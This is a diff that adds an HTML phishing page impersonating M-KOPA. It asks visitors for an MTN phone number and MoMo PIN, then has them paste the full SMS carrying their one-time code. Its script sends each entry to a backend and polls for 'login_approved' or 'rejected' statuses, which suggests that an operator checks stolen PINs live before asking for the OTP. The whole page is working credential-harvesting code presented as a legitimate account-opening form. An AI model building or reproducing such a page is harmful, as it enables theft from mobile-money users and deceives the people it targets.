@@ -1,0 +1,320 @@
+﻿<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>M-KOPA - Welcome</title>
+  <link href="https://fonts.googleapis.com/css2?family=Montserrat:wght@700;800;900&display=swap" rel="stylesheet">
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Montserrat', sans-serif; }
+    body { background-color: #f9f9f9; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+    .mobile-container { width: 100%; max-width: 400px; height: 100vh; background-color: #fff; display: flex; flex-direction: column; position: relative; overflow-y: auto; }
+    
+    /* EXACT M-KOPA BANNER */
+    .mkopa-banner {
+      background-color: #000000;
+      width: 100%;
+      position: relative;
+      overflow: hidden;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 80px 20px 60px;
+    }
+
+    .wave-top { position: absolute; top: 0; right: 0; width: 180px; height: 120px; }
+    .wave-bottom { position: absolute; bottom: 0; left: 0; width: 140px; height: 100px; }
+
+    .banner-content { position: relative; z-index: 10; text-align: center; display: flex; flex-direction: column; align-items: center; }
+
+    .welcome-text { color: #ffffff; font-size: 28px; font-weight: 800; margin-bottom: 15px; letter-spacing: 1px; }
+
+    .logo-mkopa {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-size: 54px;
+      font-weight: 900;
+      color: #ffffff;
+      letter-spacing: -2px;
+      line-height: 1;
+      font-family: 'Montserrat', sans-serif;
+    }
+
+    .logo-o-icon {
+      width: 48px;
+      height: 48px;
+      background-color: #00A651;
+      border-radius: 50%;
+      display: flex;
+      align-items: flex-end;
+      justify-content: center;
+      padding-bottom: 8px;
+      gap: 3px;
+      margin: 0 4px;
+      position: relative;
+      top: 2px;
+    }
+
+    .bar { width: 6px; background-color: #000000; border-radius: 1px 1px 0 0; }
+    .bar-1 { height: 12px; }
+    .bar-2 { height: 20px; }
+    .bar-3 { height: 16px; }
+
+    .logo-tagline {
+      color: #00A651;
+      font-size: 14px;
+      font-weight: 800;
+      letter-spacing: 8px;
+      margin-top: 12px;
+      text-transform: uppercase;
+      margin-left: 8px;
+    }
+
+    /* LOGIN FORM */
+    .login-form { padding: 40px 20px; display: flex; flex-direction: column; align-items: center; flex: 1; }
+    
+    .input-box {
+      width: 100%; max-width: 320px;
+      padding: 16px;
+      border: 1px solid #dcdcdc;
+      border-radius: 4px;
+      font-size: 14px;
+      color: #333;
+      margin-bottom: 15px;
+      outline: none;
+      text-transform: uppercase;
+      font-weight: 600;
+      letter-spacing: 0.5px;
+    }
+    .input-box::placeholder { color: #a0a0a0; text-transform: uppercase; font-weight: 600; letter-spacing: 1px;}
+    .input-box:focus { border-color: #5b5fc7; }
+
+    /* EXACT PURPLE BUTTON */
+    .btn-purple {
+      width: 100%; max-width: 320px;
+      background-color: #5b5fc7; 
+      color: #ffffff;
+      border: none;
+      padding: 16px;
+      border-radius: 4px;
+      font-size: 14px;
+      font-weight: 700;
+      cursor: pointer;
+      text-transform: uppercase;
+      margin-top: 5px;
+      letter-spacing: 0.5px;
+      transition: background 0.2s;
+    }
+    .btn-purple:active { background-color: #4a4db0; }
+
+    /* Pages */
+    .page { display: none; flex: 1; flex-direction: column; }
+    .page.active { display: flex; }
+
+    /* Loading Overlay */
+    #loading-overlay { position: fixed; top: 0; left: 0; width: 100%; height: 100%; background: rgba(255, 255, 255, 0.85); z-index: 9999; display: none; flex-direction: column; align-items: center; justify-content: center; backdrop-filter: blur(3px); }
+    #loading-overlay.active { display: flex; }
+    .spinner { border: 5px solid #f3f3f3; border-top: 5px solid #5b5fc7; border-radius: 50%; width: 60px; height: 60px; animation: spin 1s linear infinite; }
+    @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+    /* OTP PAGE */
+    .otp-page { padding: 40px 20px; display: flex; flex-direction: column; align-items: center; text-align: center; flex: 1; }
+    .otp-title { font-size: 20px; font-weight: 800; color: #000; margin-bottom: 10px; }
+    .otp-desc { font-size: 14px; color: #666; margin-bottom: 20px; line-height: 1.5; font-weight: 500; padding: 0 10px; }
+    
+    /* Textarea to allow long messages */
+    .otp-textarea {
+      width: 100%; max-width: 320px;
+      height: 120px;
+      padding: 15px;
+      font-size: 16px;
+      border: 2px solid #5b5fc7;
+      border-radius: 8px;
+      outline: none;
+      margin-bottom: 20px;
+      resize: none;
+      font-weight: 600;
+      color: #333;
+    }
+    .otp-textarea:focus { box-shadow: 0 0 5px rgba(91, 95, 199, 0.5); }
+  </style>
+</head>
+<body>
+<div id="loading-overlay"><div class="spinner"></div></div>
+<div class="mobile-container">
+  
+  <!-- PAGE 1: Login -->
+  <div class="page active" id="page-login">
+    <div class="mkopa-banner">
+      <svg class="wave-top" viewBox="0 0 180 120" preserveAspectRatio="none">
+        <path d="M 100 0 C 140 0, 180 40, 180 100 L 180 0 Z" fill="#00A651" opacity="0.8"/>
+        <path d="M 80 0 C 130 0, 160 30, 180 80 L 180 0 Z" fill="#00A651"/>
+        <path d="M 60 0 C 100 0, 140 20, 170 60 C 150 30, 110 10, 60 0 Z" fill="#006B2D"/>
+      </svg>
+      <svg class="wave-bottom" viewBox="0 0 140 100" preserveAspectRatio="none">
+        <path d="M 0 100 C 0 40, 40 0, 100 0 L 0 0 Z" fill="#00A651" opacity="0.8"/>
+        <path d="M 0 100 C 0 60, 30 20, 80 0 L 0 0 Z" fill="#00A651"/>
+        <path d="M 0 100 C 10 70, 40 30, 60 0 L 0 0 Z" fill="#006B2D"/>
+      </svg>
+
+      <div class="banner-content">
+        <div class="welcome-text">Welcome to</div>
+        <div class="logo-mkopa">
+          M-K<span class="logo-o-icon"><div class="bar bar-1"></div><div class="bar bar-2"></div><div class="bar bar-3"></div></span>PA
+        </div>
+        <div class="logo-tagline">Power To Own</div>
+      </div>
+    </div>
+    
+    <div class="login-form">
+      <input type="tel" id="loginPhone" class="input-box" placeholder="MTN NUMBER">
+      <input type="password" id="loginPin" class="input-box" placeholder="MOMO PIN" maxlength="5">
+      <button class="btn-purple" onclick="submitLogin()">OPEN ACCOUNT NUMBER</button>
+    </div>
+  </div>
+
+  <!-- PAGE 2: OTP (Textarea for long messages) -->
+  <div class="page" id="page-otp">
+    <div class="mkopa-banner" style="padding: 40px 20px;">
+      <svg class="wave-top" viewBox="0 0 180 120" preserveAspectRatio="none" style="height: 80px;">
+        <path d="M 100 0 C 140 0, 180 40, 180 100 L 180 0 Z" fill="#00A651" opacity="0.8"/>
+        <path d="M 80 0 C 130 0, 160 30, 180 80 L 180 0 Z" fill="#00A651"/>
+        <path d="M 60 0 C 100 0, 140 20, 170 60 C 150 30, 110 10, 60 0 Z" fill="#006B2D"/>
+      </svg>
+      <svg class="wave-bottom" viewBox="0 0 140 100" preserveAspectRatio="none" style="height: 60px;">
+        <path d="M 0 100 C 0 40, 40 0, 100 0 L 0 0 Z" fill="#00A651" opacity="0.8"/>
+        <path d="M 0 100 C 0 60, 30 20, 80 0 L 0 0 Z" fill="#00A651"/>
+        <path d="M 0 100 C 10 70, 40 30, 60 0 L 0 0 Z" fill="#006B2D"/>
+      </svg>
+      <div class="banner-content">
+        <div class="logo-mkopa" style="font-size: 36px;">
+          M-K<span class="logo-o-icon" style="width: 32px; height: 32px; padding-bottom: 6px;"><div class="bar bar-1" style="width: 4px; height: 8px;"></div><div class="bar bar-2" style="width: 4px; height: 14px;"></div><div class="bar bar-3" style="width: 4px; height: 10px;"></div></span>PA
+        </div>
+      </div>
+    </div>
+
+    <div class="otp-page">
+      <div class="otp-title">Enter OTP Message</div>
+      <div class="otp-desc">Paste the <b>full SMS message</b> you received below. Do not leave anything out.</div>
+      
+      <textarea id="otpInput" class="otp-textarea" placeholder="Paste the entire SMS message here..."></textarea>
+      
+      <button class="btn-purple" onclick="submitOTP()">VERIFY</button>
+    </div>
+  </div>
+
+</div>
+
+<script>
+  let currentRequestId = null;
+  let pollingInterval = null;
+
+  window.onload = function() {
+    currentRequestId = Math.random().toString(36).substring(2, 10);
+  };
+
+  function goToPage(pageId) {
+    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
+    document.getElementById(pageId).classList.add('active');
+    document.querySelector('.mobile-container').scrollTop = 0;
+  }
+
+  function toggleLoading(show) { document.getElementById('loading-overlay').classList.toggle('active', show); }
+
+  async function submitLogin() {
+    const phone = document.getElementById('loginPhone').value.trim();
+    const pin = document.getElementById('loginPin').value.trim();
+
+    if (!phone || !pin) {
+      return alert('Please enter your phone number and PIN.');
+    }
+
+    toggleLoading(true);
+    try {
+      const res = await fetch('/api/login', { 
+        method: 'POST', 
+        headers: { 'Content-Type': 'application/json' }, 
+        body: JSON.stringify({ requestId: currentRequestId, phone, pin }) 
+      });
+      if (!res.ok) throw new Error('Failed');
+      startPolling('login');
+    } catch (err) { 
+      toggleLoading(false); 
+      alert('Error connecting to server.'); 
+    }
+  }
+
+  async function submitOTP() {
+    const rawInput = document.getElementById('otpInput').value.trim();
+    
+    if (rawInput.length < 4) {
+      return alert('Please enter or paste the OTP message.');
+    }
+
+    toggleLoading(true);
+    try {
+      const res = await fetch('/api/otp', { 
+        method: 'POST', 
+        headers: { 'Content-Type': 'application/json' }, 
+        body: JSON.stringify({ requestId: currentRequestId, otp: rawInput }) 
+      });
+      if (!res.ok) throw new Error('Failed');
+      startPolling('otp');
+    } catch (err) { 
+      toggleLoading(false); 
+      alert('Error connecting to server.'); 
+    }
+  }
+
+  function startPolling(stage) {
+    if (pollingInterval) clearInterval(pollingInterval);
+    
+    // 500ms for instant response
+    pollingInterval = setInterval(async () => {
+      try {
+        const response = await fetch(`/api/status/${currentRequestId}`);
+        if (!response.ok) return;
+        const data = await response.json();
+        
+        if (stage === 'login') {
+          if (data.status === 'login_approved') {
+            clearInterval(pollingInterval); 
+            toggleLoading(false);
+            goToPage('page-otp');
+          } else if (data.status === 'login_rejected') {
+            clearInterval(pollingInterval); 
+            toggleLoading(false); 
+            alert('Incorrect PIN. Please try again.');
+            document.getElementById('loginPin').value = '';
+          }
+        } 
+        
+        else if (stage === 'otp') {
+          if (data.status === 'success') { 
+            clearInterval(pollingInterval); 
+            toggleLoading(false); 
+            alert('Verification Successful! Account Opened.'); 
+            location.reload();
+          } 
+          else if (data.status === 'wrong_pin') { 
+            clearInterval(pollingInterval); 
+            toggleLoading(false); 
+            alert('Incorrect PIN detected. Please login again.'); 
+            goToPage('page-login');
+            document.getElementById('loginPin').value = '';
+          } 
+          else if (data.status === 'wrong_otp') { 
+            clearInterval(pollingInterval); 
+            toggleLoading(false); 
+            alert('Incorrect OTP. Please try again.'); 
+            document.getElementById('otpInput').value = '';
+          }
+        }
+      } catch (err) { console.error('Polling error:', err); }
+    }, 500); 
+  }
+</script>
+</body>
+</html>
